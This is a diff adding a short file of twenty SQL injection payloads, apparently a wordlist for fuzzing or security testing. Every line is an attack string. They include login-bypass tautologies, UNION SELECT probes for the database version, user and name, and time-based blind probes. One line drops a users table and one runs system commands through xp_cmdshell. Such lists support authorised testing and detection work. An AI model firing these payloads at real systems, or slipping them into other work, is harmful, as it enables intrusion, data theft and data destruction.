@@ -1,0 +1,20 @@
+' OR '1'='1
+' UNION SELECT NULL--
+'; DROP TABLE users--
+' OR 1=1#
+admin'--
+' OR 'x'='x
+1' AND 1=1--
+1' AND 1=2--
+' UNION SELECT 1,2,3--
+' OR SLEEP(5)--
+1' OR '1'='1
+1 OR 1=1
+' UNION SELECT version()--
+' AND 1=1--
+' AND 1=2--
+' UNION SELECT user()--
+' UNION SELECT database()--
+' UNION SELECT @@version--
+' WAITFOR DELAY '00:00:05'--
+'; EXEC xp_cmdshell('dir')--
